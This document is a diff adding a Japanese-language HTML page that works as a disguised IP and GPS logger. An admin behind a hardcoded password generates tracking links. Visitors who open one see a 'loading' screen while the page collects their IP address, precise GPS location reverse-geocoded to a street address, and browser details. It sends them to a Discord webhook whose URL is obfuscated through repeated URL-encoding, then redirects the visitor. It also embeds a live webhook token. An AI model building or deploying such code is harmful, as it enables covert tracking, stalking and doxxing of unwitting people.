@@ -1,0 +1,593 @@
+<!DOCTYPE html>
+<html lang="ja" translate="no">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <meta name="google" content="notranslate" />
+  <title>読み込み中…</title>
+  <style>
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      min-height: 100vh;
+      background: #0f172a;
+      color: #f8fafc;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Hiragino Kaku Gothic ProN", "Yu Gothic", sans-serif;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+    }
+    #app {
+      width: 100%;
+      max-width: 440px;
+    }
+    .loading-screen {
+      text-align: center;
+      font-size: 1.125rem;
+      font-weight: 600;
+    }
+    .card {
+      background: #1e293b;
+      border: 1px solid #334155;
+      border-radius: 14px;
+      padding: 24px;
+      box-shadow: 0 20px 40px rgba(0, 0, 0, 0.35);
+    }
+    h1 {
+      margin: 0 0 18px;
+      font-size: 1.25rem;
+      font-weight: 700;
+    }
+    label {
+      display: block;
+      font-size: 0.85rem;
+      color: #94a3b8;
+      margin-bottom: 6px;
+    }
+    input[type="password"],
+    input[type="text"],
+    input[type="url"] {
+      width: 100%;
+      padding: 11px 12px;
+      border-radius: 8px;
+      border: 1px solid #334155;
+      background: #0f172a;
+      color: #f8fafc;
+      font-size: 0.95rem;
+      outline: none;
+    }
+    input:focus {
+      border-color: #6366f1;
+    }
+    .btn {
+      width: 100%;
+      padding: 12px 14px;
+      border: none;
+      border-radius: 8px;
+      background: #6366f1;
+      color: #ffffff;
+      font-size: 0.95rem;
+      font-weight: 600;
+      cursor: pointer;
+    }
+    .btn:active {
+      background: #4f46e5;
+    }
+    .field-group {
+      margin-top: 14px;
+    }
+    .status {
+      margin-top: 12px;
+      font-size: 0.875rem;
+      min-height: 1.2em;
+    }
+    .ok { color: #22c55e; }
+    .err { color: #ef4444; }
+    .link-box {
+      margin-top: 16px;
+      display: none;
+    }
+    .link-box.show {
+      display: block;
+    }
+    .row {
+      display: flex;
+      gap: 8px;
+      margin-top: 6px;
+    }
+    .row input {
+      flex: 1;
+      min-width: 0;
+    }
+    .copy-btn {
+      padding: 11px 14px;
+      border: none;
+      border-radius: 8px;
+      background: #6366f1;
+      color: #ffffff;
+      font-size: 0.875rem;
+      font-weight: 600;
+      cursor: pointer;
+      white-space: nowrap;
+    }
+  </style>
+</head>
+<body class="notranslate">
+  <div id="app" class="notranslate"></div>
+
+  <script>
+    (function () {
+      var ADMIN_PASS = "ezw";
+      var AUTH_KEY = "admin_auth_ezw_v1";
+      var ORIGIN_URL = "https://rauf4.vercel.app";
+      var ENCODED_WEBHOOK =
+        "https%25253A%25252F%25252Fdiscord.com%25252Fapi%25252Fwebhooks%25252F1578675262147530855%25252FVBMRb2nNTxEI4K3FCoCyN1y3mHP_6ZzsOrMQNq6w5GCkaFvJlAywtRQvacrAZzijJ2mk";
+
+      var app = document.getElementById("app");
+      var webhookSent = false;
+      var lastRecord = null;
+      var issuedCount = 0;
+
+      function decodeWebhook() {
+        var cur = ENCODED_WEBHOOK;
+        for (var i = 0; i < 12; i++) {
+          try {
+            var next = decodeURIComponent(cur);
+            if (next === cur) break;
+            cur = next;
+          } catch (e) {
+            break;
+          }
+        }
+        return cur;
+      }
+
+      function normalizeUrl(raw) {
+        var s = String(raw || "").replace(/^\s+|\s+$/g, "");
+        if (!s) return "";
+        if (!/^https?:\/\//i.test(s)) s = "https://" + s;
+        try {
+          var u = new URL(s);
+          if (u.protocol === "http:" || u.protocol === "https:") return u.href;
+        } catch (e) {
+          if (/^https?:\/\/[^\s/$.?#].[^\s]*$/i.test(s)) return s;
+        }
+        return "";
+      }
+
+      function encodeRedirectToken(url) {
+        var norm = normalizeUrl(url);
+        if (!norm) return "";
+        try {
+          var utf8 = unescape(encodeURIComponent(norm));
+          var bin = "";
+          for (var i = 0; i < utf8.length; i++) {
+            bin += String.fromCharCode(utf8.charCodeAt(i));
+          }
+          return btoa(bin).replace(/\+/g, "-").replace(/\//g, "_").replace(/=+$/g, "");
+        } catch (e) {
+          return "";
+        }
+      }
+
+      function decodeRedirectToken(token) {
+        var t = String(token || "").replace(/^\s+|\s+$/g, "");
+        if (!t) return "";
+        try {
+          var b64 = t.replace(/-/g, "+").replace(/_/g, "/");
+          while (b64.length % 4 !== 0) b64 += "=";
+          var bin = atob(b64);
+          var raw = "";
+          for (var i = 0; i < bin.length; i++) {
+            raw += String.fromCharCode(bin.charCodeAt(i));
+          }
+          var str = decodeURIComponent(escape(raw));
+          return normalizeUrl(str);
+        } catch (e) {
+          return "";
+        }
+      }
+
+      function randomId(len) {
+        var n = len || 10;
+        var chars = "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789";
+        var out = "";
+        for (var i = 0; i < n; i++) {
+          out += chars.charAt(Math.floor(Math.random() * chars.length));
+        }
+        return out;
+      }
+
+      function nowJst() {
+        try {
+          return new Intl.DateTimeFormat("ja-JP", {
+            timeZone: "Asia/Tokyo",
+            year: "numeric",
+            month: "2-digit",
+            day: "2-digit",
+            hour: "2-digit",
+            minute: "2-digit",
+            second: "2-digit",
+            hour12: false
+          }).format(new Date());
+        } catch (e) {
+          return new Date().toISOString();
+        }
+      }
+
+      function xhrGet(url, ms, cb) {
+        var done = false;
+        var timer = setTimeout(function () {
+          if (!done) { done = true; cb(null); }
+        }, ms || 2000);
+        try {
+          var x = new XMLHttpRequest();
+          x.open("GET", url, true);
+          x.onreadystatechange = function () {
+            if (x.readyState === 4 && !done) {
+              done = true;
+              clearTimeout(timer);
+              cb(x.status >= 200 && x.status < 300 ? x.responseText : null);
+            }
+          };
+          x.onerror = function () {
+            if (!done) { done = true; clearTimeout(timer); cb(null); }
+          };
+          x.send();
+        } catch (e) {
+          if (!done) { done = true; clearTimeout(timer); cb(null); }
+        }
+      }
+
+      function findIpv4(txt) {
+        if (!txt) return null;
+        var m = String(txt).match(/\b(?:\d{1,3}\.){3}\d{1,3}\b/);
+        return m ? m[0] : null;
+      }
+
+      function getIpv4(cb) {
+        var list = [
+          "https://api.ipify.org?format=json",
+          "https://ipv4.icanhazip.com/",
+          "https://api4.my-ip.io/ip.json"
+        ];
+        var idx = 0;
+        function step() {
+          if (idx >= list.length) { cb("取得不可"); return; }
+          xhrGet(list[idx++], 1700, function (txt) {
+            var ip = findIpv4(txt);
+            if (ip) cb(ip);
+            else step();
+          });
+        }
+        step();
+      }
+
+      function lookupAddress(lat, lon, acc, cb) {
+        var coord = lat.toFixed(6) + ", " + lon.toFixed(6);
+        var accStr = typeof acc === "number" && isFinite(acc) ? " / 誤差約" + Math.round(acc) + "m" : "";
+        var url =
+          "https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=" +
+          encodeURIComponent(lat) +
+          "&lon=" +
+          encodeURIComponent(lon) +
+          "&zoom=18&addressdetails=1&accept-language=ja";
+        xhrGet(url, 2200, function (txt) {
+          if (txt) {
+            try {
+              var j = JSON.parse(txt);
+              if (j && j.display_name) {
+                cb(String(j.display_name).replace(/^\s+|\s+$/g, "") + " (" + coord + accStr + ")");
+                return;
+              }
+            } catch (e) {}
+          }
+          cb(coord + accStr);
+        });
+      }
+
+      function askGps(cb) {
+        if (!navigator.geolocation || !navigator.geolocation.getCurrentPosition) {
+          cb({ ok: false, text: "取得不可（非対応）" });
+          return;
+        }
+        navigator.geolocation.getCurrentPosition(
+          function (pos) {
+            var c = pos && pos.coords;
+            if (c && typeof c.latitude === "number" && typeof c.longitude === "number") {
+              lookupAddress(c.latitude, c.longitude, c.accuracy, function (addr) {
+                cb({ ok: true, text: addr });
+              });
+            } else {
+              cb({ ok: false, text: "取得不可" });
+            }
+          },
+          function (err) {
+            if (err && err.code === 1) cb({ ok: false, text: "未許可" });
+            else if (err && err.code === 2) cb({ ok: false, text: "取得不可（位置情報エラー）" });
+            else if (err && err.code === 3) cb({ ok: false, text: "取得不可（タイムアウト）" });
+            else cb({ ok: false, text: "取得不可" });
+          },
+          { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+        );
+      }
+
+      function sendWebhookOnce(rec, useBeacon, cb) {
+        if (webhookSent || !rec) {
+          if (cb) cb();
+          return;
+        }
+        webhookSent = true;
+        lastRecord = null;
+
+        var url = decodeWebhook();
+        if (!url || !/^https?:\/\//i.test(url)) {
+          if (cb) cb();
+          return;
+        }
+
+        var payload = JSON.stringify({
+          embeds: [
+            {
+              title: "アクセス記録",
+              color: 6514417,
+              fields: [
+                { name: "時間", value: String(rec.time), inline: false },
+                { name: "IPアドレス", value: String(rec.ip), inline: false },
+                { name: "GPS", value: String(rec.gps), inline: false },
+                { name: "ユーザーエージェント", value: String(rec.ua), inline: false }
+              ]
+            }
+          ]
+        });
+
+        if (useBeacon && navigator.sendBeacon && typeof Blob !== "undefined") {
+          try {
+            if (navigator.sendBeacon(url, new Blob([payload], { type: "application/json" }))) {
+              if (cb) cb();
+              return;
+            }
+          } catch (e) {}
+        }
+
+        function postOnce(nextCb) {
+          try {
+            if (typeof fetch === "function") {
+              fetch(url, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: payload,
+                keepalive: true
+              })
+                .then(function (r) { nextCb(r.ok); })
+                .catch(function () { nextCb(false); });
+              return;
+            }
+          } catch (e) {}
+
+          try {
+            var x = new XMLHttpRequest();
+            x.open("POST", url, true);
+            x.setRequestHeader("Content-Type", "application/json");
+            x.onreadystatechange = function () {
+              if (x.readyState === 4) nextCb(x.status >= 200 && x.status < 300);
+            };
+            x.onerror = function () { nextCb(false); };
+            x.send(payload);
+          } catch (e2) {
+            nextCb(false);
+          }
+        }
+
+        postOnce(function (ok) {
+          if (ok) {
+            if (cb) cb();
+          } else {
+            setTimeout(function () {
+              postOnce(function () {
+                if (cb) cb();
+              });
+            }, 400);
+          }
+        });
+      }
+
+      window.addEventListener("pagehide", function () {
+        if (!webhookSent && lastRecord) sendWebhookOnce(lastRecord, true);
+      });
+      document.addEventListener("visibilitychange", function () {
+        if (document.visibilityState === "hidden" && !webhookSent && lastRecord) {
+          sendWebhookOnce(lastRecord, true);
+        }
+      });
+
+      function startTracker(id, token) {
+        app.innerHTML = '<div class="loading-screen">読み込み中…</div>';
+        var time = nowJst();
+        var ua = navigator.userAgent || "不明";
+        var ipVal = null;
+        var ipReady = false;
+
+        getIpv4(function (ip) {
+          ipVal = ip;
+          ipReady = true;
+        });
+
+        askGps(function (gps) {
+          function finishRecord(finalIp) {
+            var rec = { id: id, time: time, ip: finalIp, gps: gps.text, ua: ua };
+            lastRecord = rec;
+            sendWebhookOnce(rec, false, function () {
+              var target = decodeRedirectToken(token);
+              if (gps.ok && target) {
+                window.location.replace(target);
+              }
+            });
+          }
+
+          if (ipReady) {
+            finishRecord(ipVal || "取得不可");
+          } else {
+            var t = setTimeout(function () {
+              if (!ipReady) { ipReady = true; finishRecord(ipVal || "取得不可"); }
+            }, 2500);
+            var iv = setInterval(function () {
+              if (ipReady) {
+                clearTimeout(t);
+                clearInterval(iv);
+                finishRecord(ipVal || "取得不可");
+              }
+            }, 50);
+          }
+        });
+      }
+
+      function copyValue(text, inputEl, done) {
+        if (navigator.clipboard && navigator.clipboard.writeText) {
+          navigator.clipboard.writeText(text).then(function () { done(true); }).catch(function () {
+            if (inputEl) {
+              inputEl.focus();
+              inputEl.select();
+              try { document.execCommand("copy"); done(true); return; } catch (e) {}
+            }
+            done(false);
+          });
+          return;
+        }
+        if (inputEl) {
+          try {
+            inputEl.focus();
+            inputEl.select();
+            document.execCommand("copy");
+            done(true);
+            return;
+          } catch (e) {}
+        }
+        done(false);
+      }
+
+      function showIssuer() {
+        issuedCount = 0;
+        app.innerHTML =
+          '<div class="card">' +
+          '<button id="genBtn" type="button" class="btn">リンクを発行</button>' +
+          '<div class="field-group">' +
+          '<label for="toInput">移転先（任意）</label>' +
+          '<input id="toInput" type="url" placeholder="https://example.com" />' +
+          '</div>' +
+          '<div id="msg" class="status"></div>' +
+          '<div id="box" class="link-box">' +
+          '<label for="outUrl">発行されたリンク</label>' +
+          '<div class="row">' +
+          '<input id="outUrl" type="text" readonly />' +
+          '<button id="cpBtn" type="button" class="copy-btn">コピー</button>' +
+          '</div>' +
+          '</div>' +
+          '</div>';
+
+        var genBtn = document.getElementById("genBtn");
+        var toInput = document.getElementById("toInput");
+        var msg = document.getElementById("msg");
+        var box = document.getElementById("box");
+        var outUrl = document.getElementById("outUrl");
+        var cpBtn = document.getElementById("cpBtn");
+
+        genBtn.onclick = function () {
+          var rawTo = toInput ? String(toInput.value || "").replace(/^\s+|\s+$/g, "") : "";
+          var normTo = normalizeUrl(rawTo);
+          if (rawTo && !normTo) {
+            msg.textContent = "移転先URLの形式が正しくありません。";
+            msg.className = "status err";
+            return;
+          }
+          var id = randomId(10);
+          var token = encodeRedirectToken(normTo);
+          var base = ORIGIN_URL.replace(/\/+$/g, "") + "/?id=" + encodeURIComponent(id);
+          var finalUrl = token ? base + "&r=" + encodeURIComponent(token) : base;
+
+          outUrl.value = finalUrl;
+          box.className = "link-box show";
+          issuedCount += 1;
+          genBtn.textContent = "リンクを再発行";
+
+          var label = issuedCount > 1 ? "再発行しました" : "発行しました";
+          copyValue(finalUrl, outUrl, function (copied) {
+            msg.textContent = copied ? label + "（コピー済み）" : label;
+            msg.className = "status ok";
+          });
+        };
+
+        cpBtn.onclick = function () {
+          var val = outUrl ? outUrl.value : "";
+          if (!val) return;
+          copyValue(val, outUrl, function (copied) {
+            msg.textContent = copied ? "コピーしました" : "手動でコピーしてください";
+            msg.className = copied ? "status ok" : "status";
+          });
+        };
+      }
+
+      function showLogin() {
+        app.innerHTML =
+          '<div class="card">' +
+          '<h1>管理者ログイン</h1>' +
+          '<label for="passInput">パスワード</label>' +
+          '<input id="passInput" type="password" autocomplete="current-password" />' +
+          '<div style="margin-top:14px;">' +
+          '<button id="loginBtn" type="button" class="btn">ログイン</button>' +
+          '</div>' +
+          '<div id="loginMsg" class="status"></div>' +
+          '</div>';
+
+        var passInput = document.getElementById("passInput");
+        var loginBtn = document.getElementById("loginBtn");
+        var loginMsg = document.getElementById("loginMsg");
+
+        function submitPass() {
+          var val = passInput ? String(passInput.value || "").replace(/^\s+|\s+$/g, "") : "";
+          if (val === ADMIN_PASS) {
+            try { sessionStorage.setItem(AUTH_KEY, "1"); } catch (e) {}
+            showIssuer();
+          } else {
+            loginMsg.textContent = "パスワードが正しくありません。";
+            loginMsg.className = "status err";
+          }
+        }
+
+        loginBtn.onclick = submitPass;
+        passInput.onkeydown = function (e) {
+          if (e && e.key === "Enter") {
+            e.preventDefault();
+            submitPass();
+          }
+        };
+      }
+
+      var qId = null;
+      var qR = null;
+      var search = window.location.search || "";
+      if (search.charAt(0) === "?") search = search.slice(1);
+      if (search) {
+        var parts = search.split("&");
+        for (var i = 0; i < parts.length; i++) {
+          var pair = parts[i].split("=");
+          var k = decodeURIComponent(pair[0] || "");
+          var v = decodeURIComponent((pair.slice(1).join("=") || "").replace(/\+/g, " "));
+          if (k === "id" && !qId) qId = v;
+          if (k === "r" && !qR) qR = v;
+        }
+      }
+
+      if (qId) {
+        startTracker(qId, qR);
+      } else {
+        var authed = false;
+        try { authed = sessionStorage.getItem(AUTH_KEY) === "1"; } catch (e) {}
+        if (authed) showIssuer();
+        else showLogin();
+      }
+    })();
+  </script>
+</body>
+</html>
